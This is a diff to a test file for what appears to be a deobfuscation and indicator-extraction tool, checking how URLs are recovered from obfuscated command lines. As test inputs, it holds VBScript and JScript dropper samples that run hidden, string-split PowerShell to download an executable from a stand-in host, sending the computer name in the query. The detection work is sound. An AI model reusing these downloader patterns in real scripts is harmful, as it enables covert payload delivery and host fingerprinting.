@@ -248,6 +248,12 @@ test('a placeholder for what is not known cuts no indicator out of a command lin
   assert.equal(S.cutAtPlaceholder('iwr http://dl.example.invalid/ ' + M, 'http://dl.example.invalid/', [31]), false);
   assert.equal(S.cutAtPlaceholder("$u='http://dl.example.invalid/';" + M, 'http://dl.example.invalid/', [32]), false);
   assert.equal(S.cutAtPlaceholder('a.example.invalid ' + 'a.example.invalid', 'a.example.invalid', [35]), false);
+  // A URL whose host is closed in what is known is kept as far as it is
+  // known: what is not known is in its path or its query.
+  assert.equal(S.cutAtPlaceholder('iwr http://dl.example.invalid/' + M, 'http://dl.example.invalid/', [30]), false);
+  assert.equal(S.cutAtPlaceholder('iwr http://dl.example.invalid/a.php?h=' + M, 'http://dl.example.invalid/a.php?h=', [38]), false);
+  assert.equal(S.cutAtPlaceholder('iwr http://dl.example.invalid' + M, 'http://dl.example.invalid', [29]), true);
+  assert.equal(S.cutAtPlaceholder('iwr http://dl.example.invalid:80' + M, 'http://dl.example.invalid:80', [32]), true);
   // (A mark the script wrote is text.)
   assert.equal(S.cutAtPlaceholder('iwr http://dl.exa' + M + ' x' + M, 'http://dl.exa', [31]), false);
   assert.equal(S.knownWords('iwr http://dl.exa' + M, [17]), 'iwr ');
@@ -357,6 +363,29 @@ test('what is not known: no evaluator computes on it (sliced, measured, compared
   assert.equal(cmd('cmd /v:on /c "for /l %i in (1,1,2) do @echo !k!x & set k=http://w.example.invalid/'), 'echo !k!x\necho !k!x');
   assert.equal(cmd('cmd /c "set k=abc&& call echo %k:~1,2%'), 'echo bc');
   assert.equal(cmd('cmd /c "set k=abc&& call echo %k:~1,2%" & set k='), 'echo bc');
+});
+
+test('what is not known in a URL\'s path or query: the URL is kept as far as it is known, with its layers; in its host it is not', async () => {
+  // A command line that fetches a URL whose query ends in what is not
+  // known (a computer name): the host is known, and the URL up to there.
+  const vbs = [
+    'Set sh = CreateObject("WScript.Shell")',
+    'n = CreateObject("WScript.Network").ComputerName',
+    'sh.Run "pow" & "ershell -w hidden -c ""iwr ht" & "tp://dl.exa" & "mple.invalid/a.php?h=" & n & " -OutFile $env:TEMP\\a.exe""", 0',
+  ].join('\n');
+  const a = await launched(vbs, 'vbs');
+  assert.equal(a.top[0].severity, 'high');
+  assert.ok(a.top[0].iocs.some(i => i.url === 'http://dl.example.invalid/a.php?h='), JSON.stringify(a.top[0].iocs));
+  assert.ok(a.handed.some(f => f.iocs.some(i => i.url === 'http://dl.example.invalid/a.php?h=')));
+  for (const f of a.all) noMarkBits(f, 'a query that runs into what is not known');
+  // The same with what is not known inside the host: no URL.
+  const js = [
+    'var sh = new ActiveXObject("WScript.Shell");',
+    'var n = WScript.Arguments(0);',
+    'sh.Run("pow" + "ershell -nop -c \\"iwr ht" + "tp://dl.exa" + n + "\\"", 0);',
+  ].join('\n');
+  const b = await launched(js, 'js');
+  for (const f of b.all) for (const i of f.iocs || []) assert.doesNotMatch(i.url, /dl\.exa/, f.encoding + ': ' + i.url);
 });
 
 test('what is not known at the very end: the command before it is read, its layers and URL as without it', async () => {
